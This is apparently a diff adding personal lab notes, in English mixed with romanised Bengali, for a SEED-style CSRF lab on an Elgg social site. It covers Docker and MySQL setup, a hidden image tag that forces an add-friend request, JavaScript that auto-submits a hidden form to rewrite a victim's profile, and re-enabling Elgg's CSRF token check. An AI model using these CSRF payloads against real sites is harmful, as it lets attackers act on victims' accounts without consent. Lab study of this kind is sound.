@@ -1,0 +1,109 @@
+1.	First e /etc/hosts e change
+2.	docker build
+3.	docker start
+
+4.	sql i check
+
+	dockps
+	docksh id_of_mysql
+	
+	mysql -u root -pdees
+	show databases;
+	use elgg_seed
+	show tables;
+	
+	->	data onk twisted vaabe rakha
+	
+	->	install http header live
+
+5.	task - 1
+	->	visit youtube.com
+
+6.	task -2
+	->	samy
+	->	observe add-friend http request
+	->	get samy's id -> guid=59 ( edit profile e giye edit er try kore check )
+	->	link: 
+		http://www.seed-server.com/action/friends/add?
+		friend=59&__elgg_ts=1658598022&__elgg_token=EHYX7XDjPps4BZDfa2
+		HCkA&__elgg_ts=1658598022&__elgg_token=EHYX7XDjPps4BZDfa2HCkA
+	->	login as alice
+	->	view attacker's website
+	->	check friend list
+	
+	webpage: 
+		<img src="http://www.seed-server.com/action/friends/add?friend=59"
+			alt="image" width="1" height="1" />
+			
+		update docker also
+		-> docker cp attacker/addfriend.html 285f3c21a2d8:var/www/attacker/
+		
+7	task -3
+	->	login as samy and check edit profile post req
+	->	alice er id: profile page e, serve-file theke guid -> 56
+	->	redirect to http://www.seed-server.com/profile/alice
+		POST request at -> http://www.seed-server.com/action/profile/edit
+		body:
+			__elgg_token=VG5svDPvuMMpyMFikqQidw&__elgg_ts=1658598896&name=Alice&
+			description=<p>Samy is my hero <3</p>
+			&accesslevel[description]=2&briefdescription=&accesslevel[briefdescription]=2&
+			location=&accesslevel[location]=2&interests=&accesslevel[interests]=2&skills=&
+			accesslevel[skills]=2&contactemail=&accesslevel[contactemail]=2&phone=&
+			accesslevel[phone]=2&mobile=&accesslevel[mobile]=2&website=&accesslevel[website]=2
+			&twitter=&accesslevel[twitter]=2&guid=56
+	->	change in editProfile.html
+	->	update docker, clear cache.
+	->	docker cp attacker/editprofile.html 285f3c21a2d8:var/www/attacker/
+		    var fields;
+
+		    // The following are form entries need to be filled out by attackers.
+		    // The entries are made hidden, so the victim won't be able to see them.
+		    fields += "<input type='hidden' name='description' value='<p>oma tai naki</p>'>";
+		    fields += "<input type='hidden' name='accesslevel[description]' value='2'>";         
+		    fields += "<input type='hidden' name='guid' value='56'>";
+
+		    // Create a <form> element.
+		    var p = document.createElement("form");
+
+		    // Construct the form
+		    p.action = "http://www.seed-server.com/action/profile/edit";
+		    p.innerHTML = fields;
+		    p.method = "post";
+
+		    // Append the form to the current page.
+		    document.body.appendChild(p);
+
+		    // Submit the form
+		    p.submit();
+		    
+	->	task -4 without id
+	->	shomvob na: ajax does not let you use cookies.
+		
+
+	
+8.	task -4
+	->	change elgg/csrf.php (	image_www/elgg/Csrf.php  )
+	->	validate() theke first return muchhbe
+	->	docker er vitore: var/www/elgg/vendor/elgg/elgg/engine/classes/Elgg/Security
+	->	docker update, restart
+		
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+			
+
